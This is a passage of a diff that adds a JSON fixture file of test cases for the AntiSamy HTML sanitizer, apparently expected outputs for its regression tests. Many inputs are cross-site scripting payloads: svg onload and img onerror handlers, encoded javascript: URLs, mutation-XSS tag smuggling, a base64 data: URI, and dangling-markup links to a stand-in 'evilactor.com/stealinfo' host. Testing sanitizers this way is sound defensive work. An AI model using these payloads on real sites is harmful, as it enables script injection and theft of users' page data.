&lt;title&gt;Test&lt;/title&gt;\n&lt;/head&gt;\n&lt;body&gt;\n  <h1>Tricky Encoding</h1>\n  <h2>NOT Sanitized by AntiSamy</h2>\n  <ol>\n    <li><a href=\"\">X&#00058;x</a></li>\n    <li><a href=\"\">X&#00058;y</a></li>\n    <li><a href=\"\">X&#58;x</a></li>\n    <li><a href=\"\">X&#58;y</a></li>\n    <li><a href=\"\">X&#x0003A;x</a></li>\n    <li><a href=\"\">X&#x0003A;y</a></li>\n    <li><a href=\"\">X&#x3A;x</a></li>\n    <li><a href=\"\">X&#x3A;y</a></li>\n  </ol>\n  <h1>Tricky Encoding with Ampersand Encoding</h1>\n  <p>AntiSamy turns harmless payload into XSS by just decoding the encoded ampersands in the href attribute</a>\n  <ol>\n    <li><a href=\"\">X&amp;#x3A;x</a></li>\n    <li><a href=\"\">X&AMP;#x3A;x</a></li>\n    <li><a href=\"\">X&#38;#x3A;x</a></li>\n    <li><a href=\"\">X&#00038;#x3A;x</a></li>\n    <li><a href=\"\">X&#x26;#x3A;x</a></li>\n    <li><a href=\"\">X&#x00026;#x3A;x</a></li>\n  </ol>\n  <p><a href=\"\">Original without ampersand encoding</a></p>\n&lt;/body&gt;\n&lt;/html&gt;"]
+  ],
+  "AntiSamyTest::testGithubIssue33": [
+    ["javascript&#00058x=alert,x%281%29","(1)"],
+    ["<html>\n<head>\n  <title>Test</title>\n</head>\n<body>\n  <h1>Tricky Encoding</h1>\n  <h2>NOT Sanitized by AntiSamy</h2>\n  <ol>\n    <li><h3>svg onload=alert follows:</h3><svg onload=alert(1)//</li>\n  </ol>\n</body>\n</html>","&lt;html&gt;\n&lt;head&gt;\n  &lt;title&gt;Test&lt;/title&gt;\n&lt;/head&gt;\n&lt;body&gt;\n  <h1>Tricky Encoding</h1>\n  <h2>NOT Sanitized by AntiSamy</h2>\n  <ol>\n    <li><h3>svg =alert follows:</h3>&lt;svg &gt;\n  </ol>\n&lt;/body&gt;\n&lt;/html&gt;"]
+  ],
+  "AntiSamyTest::testGithubIssue40": [
+    ["<svg onload=alert(1)//","&lt;svg "]
+  ],
+  "AntiSamyTest::testGithubIssue48": [
+    ["<a href=\"//evilactor.com/stealinfo?a=xxx&b=xxx\"><span style=\"color:red;font-size:100px\">You must click me</span></a>","<a href=\"//evilactor.com/stealinfo?a=xxx&b=xxx\"><span >You must click me</span></a>"],
+    ["<div>User input: <input type=\"text\" name=\"input\" value=\"\"><a href='//evilactor.com?\"> all this info wants to be stolen with <i>danlging markup attack</i> until a single quote to close is found'</div>","<div>User input: &lt;input type=\"text\" name=\"input\" value=\"\"&gt;<a href='//evilactor.com?\"> all this info wants to be stolen with <i>danlging markup attack</i> until a single quote to close is found'>"],
+    ["<div>User input: <input type=\"text\" name=\"input\" value=\"\" data-attribute-to-steal=\"some value\">","<div>User input: &lt;input type=\"text\" name=\"input\" value=\"\" data-attribute-to-steal=\"some value\"&gt;"]
+  ],
+  "AntiSamyTest::testGithubIssue62": [
+    ["|<?ai aaa","|&lt;?ai aaa"],
+    ["<div>|<?ai aaa","<div>|&lt;?ai aaa"],
+    ["<div>|</div>",null],
+    ["<div><?foo note=\"I am XML processing instruction. I wish to be excluded\" ?></div>","<div>&lt;?foo note=\"I am XML processing instruction. I wish to be excluded\" ?&gt;</div>"],
+    ["<?foo","&lt;?foo"],
+    ["<?xml-stylesheet type=\"text/css\" href=\"style.css\"?>","&lt;?xml-stylesheet type=\"text/css\" href=\"style.css\"?&gt;"]
+  ],
+  "AntiSamyTest::testGithubIssue81": [
+    ["<p style=\"color: red !important\">Some Text</p>","<p >Some Text</p>"],
+    ["<p style=\"color: red\">Some Text</p>","<p >Some Text</p>"]
+  ],
+  "AntiSamyTest::entityReferenceEncodedInHtmlAttribute": [
+    ["<p><a href=\"javascript&#00058x=1,%61%6c%65%72%74%28%22%62%6f%6f%6d%22%29\">xss</a></p>","<p><a href=\"\">xss</a></p>"]
+  ],
+  "AntiSamyTest::testGithubIssue99": [
+    ["<p lang=\"en-GB\">This paragraph is defined as British English.</p>",null]
+  ],
+  "AntiSamyTest::testGithubIssue101": [
+    ["<p style=\"margin: 0.0001pt;\">Some text.</p>","<p >Some text.</p>"],
+    ["<p style=\"margin: 10000000pt;\">Some text.</p>","<p >Some text.</p>"],
+    ["<p style=\"margin: 1.0E-4pt;\">Some text.</p>","<p >Some text.</p>"],
+    ["<p style=\"margin: 1.0E+4pt;\">Some text.</p>","<p >Some text.</p>"]
+  ],
+  "AntiSamyTest::testCSSUnits": [
+    ["<div style=\"width:50vw;height:50vh;padding:1rpc;\">\n\t<p style=\"font-size:1.5ex;padding-left:1rem;padding-top:16px;\">Some text.</p>\n</div>","<div >\n\t<p >Some text.</p>\n</div>"]
+  ],
+  "AntiSamyTest::testXSSInsideSelectOptionStyle": [
+    ["<select><option><style>h1{color:black;}</style></option></select>","&lt;select&gt;<option>&lt;style&gt;h1{color:black;}&lt;/style&gt;</option>&lt;/select&gt;"],
+    ["<select><option><style><script>alert(1)</script></style></option></select>","&lt;select&gt;<option>&lt;style&gt;&lt;/style&gt;</option>&lt;/select&gt;"]
+  ],
+  "AntiSamyTest::testImportedStylesParsing": [
+    ["<style type='text/css'>\n\t@import url(https://raw.githubusercontent.com/nahsra/antisamy/main/src/test/resources/s/slashdot.org_files/classic.css);\n\t@import url(https://raw.githubusercontent.com/nahsra/antisamy/main/src/test/resources/s/slashdot.org_files/providers.css);\n\t.very-specific-antisamy {font: 15pt \"Arial\"; color: blue;}\n</style>","&lt;style type='text/css'&gt;\n\t@import url(https://raw.githubusercontent.com/nahsra/antisamy/main/src/test/resources/s/slashdot.org_files/classic.css);\n\t@import url(https://raw.githubusercontent.com/nahsra/antisamy/main/src/test/resources/s/slashdot.org_files/providers.css);\n\t.very-specific-antisamy {font: 15pt \"Arial\"; color: blue;}\n&lt;/style&gt;"],
+    ["<![CDATA[/* */]]>","&lt;![CDATA[/* */]]>"]
+  ],
+  "AntiSamyTest::testNoopenerAndNoreferrer": [
+    ["<a>Link text</a>",null],
+    ["<a target=\"_blank\">Link text</a>",null],
+    ["<a target='_blank' rel='nofollow'>Link text</a>",null],
+    ["<a target='_self'>Link text</a>",null],
+    ["<a target='_self' rel='nofollow'>Link text</a>",null],
+    ["<a target='_blank' rel='noopener'>Link text</a>",null]
+  ],
+  "AntiSamyTest::testLeadingDashOnPropertyName": [
+    ["<style type='text/css'>\n\t.very-specific-antisamy { -moz-border-radius: inherit ; -webkit-border-radius: 25px 10px 5px 10px;}\n</style>","&lt;style type='text/css'&gt;\n\t.very-specific-antisamy { -moz-border-radius: inherit ; -webkit-border-radius: 25px 10px 5px 10px;}\n&lt;/style&gt;"]
+  ],
+  "AntiSamyTest::testScansWithDifferentPolicyLoading": [
+    ["<span>text</span>",null]
+  ],
+  "AntiSamyTest::testGithubIssue151": [
+    ["<img style=\"FLOAT: right; CURSOR: hand\" src=\"http://site.com/pic.jpg\" />","<img  src=\"http://site.com/pic.jpg\" />"]
+  ],
+  "AntiSamyTest::testSmuggledTagsInStyleContentCase1": [
+    ["<select<style/>W<xmp<script>alert(1)</script>","&lt;select&lt;style/&gt;W&lt;xmp"],
+    ["<select<style/>k<input<</>input/onfocus=alert(1)>","&lt;select&lt;style/&gt;k&lt;input&lt;&lt;/&gt;input/=alert&#40;1&#41;>"],
+    ["<input","&lt;input"]
+  ],
+  "AntiSamyTest::testMalformedPIScan": [
+    ["<!--><?a/","&lt;!-->&lt;?a/"],
+    ["<!--?><?a/","&lt;!--?&gt;&lt;?a/"]
+  ],
+  "AntiSamyTest::testQuotesInsideStyles": [
+    ["<span style=\"font-family: 'comic sans ms', sans-serif; color: #ba372a;\">Text</span>","<span >Text</span>"],
+    ["<span style='font-family: \"comic sans ms\", sans-serif; color: #ba372a;'>Text</span>","<span >Text</span>"]
+  ],
+  "AntiSamyTest::testSmuggledTagsInStyleContentCase2": [
+    ["<style/><listing/>]]><noembed></style><img src=x onerror=mxss(1)></noembed>","&lt;style/&gt;<listing/>]]><noembed>&lt;/style&gt;<img ></noembed>"],
+    ["<style/><math>'<noframes ></style><img src=x onerror=mxss(1)></noframes>'","&lt;style/&gt;&lt;math&gt;'<noframes >&lt;/style&gt;<img ></noframes>'"]
+  ],
+  "AntiSamyTest::testRawTextProcessingWhenPreservingComments": [
+    ["<noscript><!--</noscript><img src=x onerror=mxss(1)>-->","&lt;noscript&gt;&lt;!--&lt;/noscript&gt;<img >--&gt;"],
+    ["<textarea/><!--</textarea><img src=x onerror=mxss(1)>-->","&lt;textarea/&gt;&lt;!--&lt;/textarea&gt;<img >--&gt;"],
+    ["<xmp/><!--</xmp><img src=x onerror=mxss(1)>-->","<xmp/>&lt;!--</xmp><img >--&gt;"]
+  ],
+  "AntiSamyTest::testRegexStackOverflow": [
+    ["<img border=\"0\" width=\"320\" height=\"200\" style=\"width:3.368in;height:2.0486in\" id=\"id_123\" src=\"/url/uri\" alt=\"","&lt;img border=\"0\" width=\"320\" height=\"200\"  id=\"id_123\" src=\"/url/uri\""]
+  ],
+  "AntiSamyTest::testBangCommentsWhenPreservingComments": [
+    ["<!--<div/>--!><img src=x onerror=mxss(1)> <li>--></p>","&lt;!--<div/>--!><img > <li>--&gt;</p>"],
+    ["<!--<div/>--><img src=x onerror=mxss(1)> <li>--></p><input/>","&lt;!--<div/>--&gt;<img > <li>--></p>&lt;input/&gt;"]
+  ],
+  "AntiSamyTest::testGithubIssue453": [
+    ["<html lang=\"en\">\n<head>\n</head>\n<table>\n<SELECT NAME=\"Lang\">\n<OPTION VALUE=\"da\">Dansk</OPTION>\n<OPTION VALUE=\"en\" selected=selected>English</OPTION>\n</SELECT>\n</table>\n</html>","&lt;html lang=\"en\"&gt;\n&lt;head&gt;\n&lt;/head&gt;\n<table>\n&lt;SELECT NAME=\"Lang\"&gt;\n<OPTION VALUE=\"da\">Dansk</OPTION>\n<OPTION VALUE=\"en\" selected=selected>English</OPTION>\n&lt;/SELECT&gt;\n</table>\n&lt;/html&gt;"],
+    ["<body> <table> <select name=\"Lang\"> <option value=\"da\">Dansk</option> ","&lt;body&gt; <table> &lt;select name=\"Lang\"&gt; <option value=\"da\">Dansk</option> "]
+  ],
+  "AntiSamyTest::testGithubIssue484": [
+    ["<p>this is para data</p><br/><p>this is para data 2</p>",null],
+    ["<p>this is para data</p>\n<br/>\n<p>this is para data 2</p>",null]
+  ],
+  "AntiSamyTest::testGithubIssue546": [
+    ["<style>.cl { color: rgb(50%, 20.5%, 100%); }</style>","&lt;style&gt;.cl { color: rgb(50%, 20.5%, 100%); }&lt;/style&gt;"],
+    ["<style>*.cl {\n\tcolor: rgb(50%,20.5%,100%);\n}\n</style>","&lt;style&gt;*.cl {\n\tcolor: rgb(50%,20.5%,100%);\n}\n&lt;/style&gt;"]
+  ],
+  "AntiSamyTest::testGithubIssue546FaultyPercentagesGetFilteredByRegex": [
+    ["<style>.cl { color: rgb(50%, -20%, 150%); }</style>","&lt;style&gt;.cl { color: rgb(50%, -20%, 150%); }&lt;/style&gt;"],
+    ["<style>*.cl {\n}\n</style>","&lt;style&gt;*.cl {\n}\n&lt;/style&gt;"]
+  ],
+  "AntiSamyTest::checkStyleTag": [
+    ["</style>","&lt;/style&gt;"],
+    ["<style>/* */</style>","&lt;style&gt;/* */&lt;/style&gt;"]
+  ],
+  "AntiSamyTest::checkInlineStyle": [
+    ["<html><head/><body><p style=\"","&lt;html&gt;&lt;head/&gt;&lt;body&gt;&lt;p "],
+    ["\">test</p></body></html>","\">test</p>&lt;/body&gt;&lt;/html&gt;"],
+    ["<html>\n  <head></head>\n  <body>\n    <p style=\"","&lt;html&gt;\n  &lt;head&gt;&lt;/head&gt;\n  &lt;body&gt;\n    &lt;p "],
+    ["\">test</p>\n  </body>\n</html>","\">test</p>\n  &lt;/body&gt;\n&lt;/html&gt;"]
+  ],
+  "AntiSamyTest::testGithubIssue587": [
+    ["<a rel='nofollow' target='_blank'>Link text</a>",null]
+  ],
+  "AntiSamyTest::testCommentInsideElementIsPreserved": [
+    ["<div><!-- comment inside element --></div>","<div>&lt;!-- comment inside element --&gt;</div>"],
+    ["<div>\n  <!-- comment inside element --></div>","<div>\n  &lt;!-- comment inside element --&gt;</div>"]
+  ],
+  "AntiSamyTest::testCommentAtRootLevelIsPreserved": [
+    ["<!-- root level comment -->","&lt;!-- root level comment --&gt;"]
+  ],
+  "AntiSamyTest::testCommentBeforeElementAtRootLevel": [
+    ["<!-- header comment --><div>text</div>","&lt;!-- header comment --&gt;<div>text</div>"],
+    ["<div>text</div>",null]
+  ],
+  "AntiSamyTest::testCommentAfterElementAtRootLevel": [
+    ["<div>text</div><!-- footer comment -->","<div>text</div>&lt;!-- footer comment --&gt;"],
+    ["<div>text</div>\n<!-- footer comment -->","<div>text</div>\n&lt;!-- footer comment --&gt;"]
+  ],
+  "AntiSamyTest::testCommentBetweenElementsAtRootLevel": [
+    ["<p>first</p><!-- between --><p>second</p>","<p>first</p>&lt;!-- between --&gt;<p>second</p>"],
+    ["<p>first</p>\n<p>second</p>",null],
+    ["<p>first</p>\n<!-- between --><p>second</p>","<p>first</p>\n&lt;!-- between --&gt;<p>second</p>"]
+  ],
+  "AntiSamyTest::testMultipleCommentsAtRootLevel": [
+    ["<!-- first --><!-- second --><div>text</div><!-- third -->","&lt;!-- first --&gt;&lt;!-- second --&gt;<div>text</div>&lt;!-- third --&gt;"],
+    ["<!-- first --><!-- second --><div>text</div>\n<!-- third -->","&lt;!-- first --&gt;&lt;!-- second --&gt;<div>text</div>\n&lt;!-- third --&gt;"]
+  ],
+  "AntiSamyTest::testOnlyCommentsAtRootLevel": [
+    ["<!-- one --><!-- two --><!-- three -->","&lt;!-- one --&gt;&lt;!-- two --&gt;&lt;!-- three --&gt;"]
+  ],
+  "AntiSamyTest::testEmptyTagsDom": [
+    ["<br>",null],
+    ["<br/>",null],
+    ["<hr>",null],
+    ["<input>","&lt;input&gt;"],
+    ["<input/>","&lt;input/&gt;"],
+    ["<input></input>","&lt;input&gt;&lt;/input&gt;"],
+    ["<img/>",null],
+    ["<img></img>",null],
+    ["<meta>","&lt;meta&gt;"],
+    ["<meta/>","&lt;meta/&gt;"],
+    ["<meta></meta>","&lt;meta&gt;&lt;/meta&gt;"],
+    ["<link>","&lt;link&gt;"],
+    ["<link/>","&lt;link/&gt;"],
+    ["<link></link>","&lt;link&gt;&lt;/link&gt;"],
+    ["<param>",null],
+    ["<param/>",null],
+    ["<param></param>",null],
+    ["<area>",null],
+    ["<area/>",null],
+    ["<area></area>",null],
+    ["<base>","&lt;base&gt;"],
+    ["<base/>","&lt;base/&gt;"],
+    ["<base></base>","&lt;base&gt;&lt;/base&gt;"],
+    ["<col>",null],
+    ["<col></col>",null],
+    ["<table><colgroup><col></colgroup></table>",null],
+    ["<table>\n  <colgroup>\n    <col/>\n  </colgroup>\n</table>",null],
+    ["<table><colgroup><col></col></colgroup></table>",null],
+    ["<embed>","&lt;embed&gt;"],
+    ["<embed/>","&lt;embed/&gt;"],
+    ["<embed></embed>","&lt;embed&gt;&lt;/embed&gt;"],
+    ["<source>","&lt;source&gt;"],
+    ["<source/>","&lt;source/&gt;"],
+    ["<source></source>","&lt;source&gt;&lt;/source&gt;"],
+    ["<track>",null],
+    ["<track/>",null],
+    ["<track></track>",null],
+    ["<wbr>",null],
+    ["<wbr/>",null],
+    ["<wbr></wbr>",null],
+    ["<html></html>","&lt;html&gt;&lt;/html&gt;"],
+    ["<head></head>","&lt;head&gt;&lt;/head&gt;"],
+    ["<html>\n  <head></head>\n</html>","&lt;html&gt;\n  &lt;head&gt;&lt;/head&gt;\n&lt;/html&gt;"],
+    ["<body></body>","&lt;body&gt;&lt;/body&gt;"],
+    ["<title></title>","&lt;title&gt;&lt;/title&gt;"],
+    ["<pre></pre>",null],
+    ["<blockquote></blockquote>",null],
+    ["<h1></h1>",null],
+    ["<h2></h2>",null],
+    ["<h3></h3>",null],
+    ["<h4></h4>",null],
+    ["<h5></h5>",null],
+    ["<h6></h6>",null],
+    ["<header></header>",null],
+    ["<footer></footer>",null],
+    ["<nav></nav>",null],
+    ["<main></main>",null],
+    ["<article></article>",null],
+    ["<aside></aside>",null],
+    ["<figure></figure>",null],
+    ["<figcaption></figcaption>",null],
+    ["<picture></picture>",null],
+    ["<video></video>","&lt;video&gt;&lt;/video&gt;"],
+    ["<audio></audio>","&lt;audio&gt;&lt;/audio&gt;"],
+    ["<canvas></canvas>",null],
+    ["<map></map>",null],
+    ["<object></object>","&lt;object&gt;&lt;/object&gt;"],
+    ["<ul></ul>",null],
+    ["<ol></ol>",null],
+    ["<li></li>",null],
+    ["<dl></dl>",null],
+    ["<dt></dt>",null],
+    ["<dd></dd>",null],
+    ["<tr></tr>",null],
+    ["<td></td>",null],
+    ["<th></th>",null],
+    ["<thead></thead>",null],
+    ["<tbody></tbody>",null],
+    ["<tfoot></tfoot>",null],
+    ["<table><tr></tr></table>",null],
+    ["<table>\n  <tbody>\n    <tr></tr>\n  </tbody>\n</table>",null],
+    ["<table>\n  <tbody>\n    <tr>\n      <td></td></tr>\n  </tbody>\n</table>",null],
+    ["<table><tr><th></th></tr></table>",null],
+    ["<table>\n  <tbody>\n    <tr>\n      <th></th>\n    </tr>\n  </tbody>\n</table>",null],
+    ["<table><thead><tr><th></th></tr></thead></table>",null],
+    ["<table>\n  <thead>\n    <tr>\n      <th></th>\n    </tr>\n  </thead>\n</table>",null],
+    ["<table><tfoot><tr><td></td></tr></tfoot></table>",null],
+    ["<table>\n  <tfoot>\n    <tr>\n      <td></td></tr>\n  </tfoot>\n</table>",null],
+    ["<table><thead><tr><th></th></tr></thead><tbody><tr><td></td></tr></tbody><tfoot><tr><td></td></tr></tfoot></table>",null],
+    ["<table>\n  <thead>\n    <tr>\n      <th></th>\n    </tr>\n  </thead>\n  <tbody>\n    <tr>\n      <td></td></tr>\n  </tbody>\n  <tfoot>\n    <tr>\n      <td></td></tr>\n  </tfoot>\n</table>",null],
+    ["<colgroup></colgroup>",null],
+    ["<table><colgroup></colgroup></table>",null],
+    ["<table>\n  <colgroup></colgroup>\n</table>",null],
+    ["<caption></caption>",null],
+    ["<table><caption></caption></table>",null],
+    ["<table>\n  <caption></caption>\n</table>",null],
+    ["<button></button>","&lt;button&gt;&lt;/button&gt;"],
+    ["<label></label>",null],
+    ["<select></select>","&lt;select&gt;&lt;/select&gt;"],
+    ["<option></option>",null],
+    ["<optgroup></optgroup>",null],
+    ["<textarea></textarea>","&lt;textarea&gt;&lt;/textarea&gt;"],
+    ["<fieldset></fieldset>",null],
+    ["<legend></legend>",null],
+    ["<datalist></datalist>",null],
+    ["<output></output>",null],
+    ["<progress></progress>",null],
+    ["<meter></meter>",null],
+    ["<span></span>",null],
+    ["<a></a>",null],
+    ["<a rel=\"nofollow\"></a>",null],
+    ["<strong></strong>",null],
+    ["<em></em>",null],
+    ["<b></b>",null],
+    ["<i></i>",null],
+    ["<u></u>",null],
+    ["<s></s>",null],
+    ["<del></del>",null],
+    ["<ins></ins>",null],
+    ["<small></small>",null],
+    ["<mark></mark>",null],
+    ["<sub></sub>",null],
+    ["<sup></sup>",null],
+    ["<abbr></abbr>",null],
+    ["<cite></cite>",null],
+    ["<q></q>",null],
+    ["<dfn></dfn>",null],
+    ["<time></time>",null],
+    ["<var></var>",null],
+    ["<kbd></kbd>",null],
+    ["<samp></samp>",null],
+    ["<code></code>",null],
+    ["<details></details>",null],
+    ["<summary></summary>",null],
+    ["<dialog></dialog>",null],
+    ["<script></script>",""],
+    ["<noscript></noscript>","&lt;noscript&gt;&lt;/noscript&gt;"]
+  ],
+  "AntiSamyTest::testEmptyTagsSax": [
+    ["<html>\n  <head></head>\n  <body></body>\n</html>","&lt;html&gt;\n  &lt;head&gt;&lt;/head&gt;\n  &lt;body&gt;&lt;/body&gt;\n&lt;/html&gt;"]
+  ],
+  "AntiSamyTest::testOffsiteUrlReDoSPerformance": [
+    ["<a href=\"http://","&lt;a "],
+    ["^\">link</a>",null]
+  ],
+  "AntiSamyTest::testCssOffsiteUriReDoSPerformance": [
+    ["<div style=\"background: url('http://","&lt;div  url('http://"],
+    ["^')\">x</div>",null]
+  ],
+  "AntiSamyTest::testValidOffsiteUrls": [
+    ["<a href=\"http://example.com/index.html\">link</a>",null],
+    ["<a href=\"https://example.com/index.html\">link</a>",null],
+    ["<a href=\"ftp://files.example.com/doc.pdf\">link</a>",null],
+    ["<a href=\"ftps://secure.example.com/doc.pdf\">link</a>",null],
+    ["<a href=\"mailto:user@example.com\">email</a>",null],
+    ["<a href=\"https://admin:pass@sub.domain.example.co.uk:8080/path?a=1&b=2#section\">link</a>",null],
+    ["<a href=\"https://example.com/~user/@file_name$123.jpg?a=1+2&b=3%204\">link</a>",null],
+    ["<a href=\"https://m\u00fcnchen.de/bild.jpg\">link</a>",null],
+    ["<img src=\"https://example.com/image.png\" />",null]
+  ],
+  "AntiSamyTest::testInvalidOffsiteUrls": [
+    ["<a href=\"file:///etc/passwd\">click</a>",null],
+    ["<a href=\"data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==\">click</a>","<a href=\"\">click</a>"],
+    ["<a href=\"http://example.com^\">click</a>",null],
+    ["<a href=\"http://ex<script>ample.com\">click</a>","<a href=\"\">click</a>"]
+  ],
+  "LiteralTest::testSAXGoodResult": [
+    ["<div align=\"right\">html</div>",null]
+  ],
+  "LiteralTest::testSAXBadResult": [
+    ["<div align=\"foo\">badhtml</div>",null]
+  ],
+  "PolicyTest::constants": [
+    ["<?xml version=\"1.0\" encoding=\"ISO-8859-1\" ?>\n<anti-samy-rules xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xsi:noNamespaceSchemaLocation=\"antisamy.xsd\">\n","&lt;?xml version=\"1.0\" encoding=\"ISO-8859-1\" ?&gt;\n<anti-samy-rules xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xsi:noNamespaceSchemaLocation=\"antisamy.xsd\">\n"],
+    ["<directives>\n</directives>\n",null],
+    ["<common-attributes>\n</common-attributes>\n",null],
+    ["<global-tag-attributes>\n</global-tag-attributes>\n",null],
+    ["<dynamic-tag-attributes>\n</dynamic-tag-attributes>\n",null],
+    ["<tag-rules>\n</tag-rules>",null],
+    ["<css-rules>\n</css-rules>\n",null],
+    ["<common-regexps>\n</common-regexps>",null],
+    ["</anti-samy-rules>",null]
+  ],
+  "PolicyTest::testGetAllowedEmptyTags": [
+    ["<allowed-empty-tags>\n    <literal-list>\n                <literal value=\"td\"/>\n                <literal value=\"span\"/>\n    </literal-list>\n</allowed-empty-tags>\n",null]
+  ],
+  "PolicyTest::testGetAllowedEmptyTags_emptyList": [
+    ["<allowed-empty-tags>\n    <literal-list>\n    </literal-list>\n</allowed-empty-tags>\n",null]
+  ],
+  "PolicyTest::testGetAllowedEmptyTags_emptySection": [
+    ["<allowed-empty-tags>\n</allowed-empty-tags>\n",null]
+  ],
+  "PolicyTest::testGetRequireClosingTags": [
+    ["<require-closing-tags>\n    <literal-list>\n                <literal value=\"td\"/>\n                <literal value=\"span\"/>\n    </literal-list>\n</require-closing-tags>\n",null]
+  ],
+  "PolicyTest::testGetRequireClosingTags_emptyList": [
+    ["<require-closing-tags>\n    <literal-list>\n    </literal-list>\n</require-closing-tags>\n",null]
+  ],
+  "PolicyTest::testGetRequireClosingTags_emptySection": [
+    ["<require-closing-tags>\n</require-closing-tags>\n",null]
+  ],
+  "PolicyTest::testInvalidPolicies": [
+    ["<notSupportedTag>\n</notSupportedTag>\n",null],
+    ["No PolicyException thrown for <notSupportedTag>.",null],
+    ["<tag-rules>\n</tag-rules>\n",null],
+    ["No PolicyException thrown when <tag-rules> duplicated.",null],
+    ["<tag-rules>",null],
+    ["</tag-rules>",null],
+    ["No PolicyException thrown when <tag-rules> missing.",null]
+  ],
+  "PolicyTest::testSchemaValidationWithOptionallyDefinedTags": [
+    ["<allowed-empty-tags>\n    <literal-list>\n                <literal value=\"span\"/>\n    </literal-list>\n</allowed-empty-tags>\n",null],
+    ["<require-closing-tags>\n    <literal-list>\n                <literal value=\"span\"/>\n    </literal-list>\n</require-closing-tags>\n",null]
+  ],
+  "PolicyTest::testGithubIssue66": [
+    ["<tag-rules><tag name=\"tag1\" action=\"validate\">   <attribute name=\"attribute1\">       <regexp-list>           <regexp value=\".*\"/>       </regexp-list>   </attribute></tag></tag-rules>",null],
+    ["<tag1 attribute1='Line 1\u2028Line 2'>Content</tag1>",null]
+  ],
+  "AntiSamyTest (java-html-sanitizer)::testIllegalXML": [
+    ["<a href=\"http://www.test.com\" rel=\"nofollow\"></a>",null]
+  ],
+  "AntiSamyTest (java-html-sanitizer)::testPreviousBugs": [
+    [".*<hr(\\s*)/>.*",null],
+    ["font-family:&#39;geneva&#39; , &#39;arial&#39; , &#39;courier new&#39; , sans-serif",null],
+    ["<style type=\"text/css\"><![CDATA[P {\n     font-family: \"Arial Unicode MS\";\n}\n]]></style>","&lt;style type=\"text/css\"&gt;&lt;![CDATA[P {\n     font-family: \"Arial Unicode MS\";\n}\n]]>&lt;/style&gt;"],
+    ["<div style=\"color:#fff\">Test 3 letter code</div>","<div >Test 3 letter code</div>"],
+    ["<div style=\"color:#000000\">Test</div>","<div >Test</div>"],
+    ["<div>text </div>",null],
+    ["<div>text &lt;[endif]--&gt;</div>",null],
+    ["<div>text  comment &lt;[endif]--&gt;</div>",null],
+    ["<span style=\"font-weight:bold\">Hello World!</span>","<span >Hello World!</span>"],
+    ["<td char='.'>test</td>",null],
+    ["<td char='..'>test</td>",null],
+    ["<td char='&quot;'>test</td>",null],
+    ["<td char='&quot;a'>test</td>",null],
+    ["<td char='&quot;&amp;'>test</td>",null]
+  ],
+  "AntiSamyTest (java-html-sanitizer)::testValidateParamAsEmbed": [
+    ["<object height=\"340\" width=\"560\"><param name=\"movie\" value=\"http://www.youtube.com/v/IyAyd4WnvhU&amp;hl=en&amp;fs=1&amp;\" /><param name=\"allowFullScreen\" value=\"true\" /><param name=\"allowscriptaccess\" value=\"always\" /><embed allowfullscreen=\"true\" allowscriptaccess=\"always\" height=\"340\" src=\"http://www.youtube.com/v/IyAyd4WnvhU&amp;hl=en&amp;fs=1&amp;\" type=\"application/x-shockwave-flash\" width=\"560\" /></object>","&lt;object height=\"340\" width=\"560\"&gt;<param name=\"movie\" value=\"http://www.youtube.com/v/IyAyd4WnvhU&amp;hl=en&amp;fs=1&amp;\" /><param name=\"allowFullScreen\" value=\"true\" /><param name=\"allowscriptaccess\" value=\"always\" />&lt;embed allowfullscreen=\"true\" allowscriptaccess=\"always\" height=\"340\" src=\"http://www.youtube.com/v/IyAyd4WnvhU&amp;hl=en&amp;fs=1&amp;\" type=\"application/x-shockwave-flash\" width=\"560\" /&gt;&lt;/object&gt;"],
+    ["<object width=\"560\" height=\"340\"><param name=\"movie\" value=\"http://www.youtube.com/v/IyAyd4WnvhU&amp;hl=en&amp;fs=1&amp;\"><param name=\"allowFullScreen\" value=\"true\"><param name=\"allowscriptaccess\" value=\"always\"><embed src=\"http://www.youtube.com/v/IyAyd4WnvhU&amp;hl=en&amp;fs=1&amp;\" type=\"application/x-shockwave-flash\" allowscriptaccess=\"always\" allowfullscreen=\"true\" width=\"560\" height=\"340\"></embed></object>","&lt;object width=\"560\" height=\"340\"&gt;<param name=\"movie\" value=\"http://www.youtube.com/v/IyAyd4WnvhU&amp;hl=en&amp;fs=1&amp;\"><param name=\"allowFullScreen\" value=\"true\"><param name=\"allowscriptaccess\" value=\"always\">&lt;embed src=\"http://www.youtube.com/v/IyAyd4WnvhU&amp;hl=en&amp;fs=1&amp;\" type=\"application/x-shockwave-flash\" allowscriptaccess=\"always\" allowfullscreen=\"true\" width=\"560\" height=\"340\"&gt;&lt;/embed&gt;&lt;/object&gt;"],
+    ["<object height=\"340\" width=\"560\"><param name=\"allowFullScreen\" value=\"true\" /><param name=\"allowscriptaccess\" value=\"always\" /><embed allowfullscreen=\"true\" allowscriptaccess=\"always\" height=\"340\" src=\"http://www.youtube.com/v/IyAyd4WnvhU&amp;hl=en&amp;fs=1&amp;\" type=\"application/x-shockwave-flash\" width=\"560\" /></object>","&lt;object height=\"340\" width=\"560\"&gt;<param name=\"allowFullScreen\" value=\"true\" /><param name=\"allowscriptaccess\" value=\"always\" />&lt;embed allowfullscreen=\"true\" allowscriptaccess=\"always\" height=\"340\" src=\"http://www.youtube.com/v/IyAyd4WnvhU&amp;hl=en&amp;fs=1&amp;\" type=\"application/x-shockwave-flash\" width=\"560\" /&gt;&lt;/object&gt;"],
+    ["<object width=\"560\" height=\"340\"><param name=\"allowFullScreen\" value=\"true\"><param name=\"allowscriptaccess\" value=\"always\"><embed src=\"http://www.youtube.com/v/IyAyd4WnvhU&amp;hl=en&amp;fs=1&amp;\" type=\"application/x-shockwave-flash\" allowscriptaccess=\"always\" allowfullscreen=\"true\" width=\"560\" height=\"340\"></embed></object>","&lt;object width=\"560\" height=\"340\"&gt;<param name=\"allowFullScreen\" value=\"true\"><param name=\"allowscriptaccess\" value=\"always\">&lt;embed src=\"http://www.youtube.com/v/IyAyd4WnvhU&amp;hl=en&amp;fs=1&amp;\" type=\"application/x-shockwave-flash\" allowscriptaccess=\"always\" allowfullscreen=\"true\" width=\"560\" height=\"340\"&gt;&lt;/embed&gt;&lt;/object&gt;"],
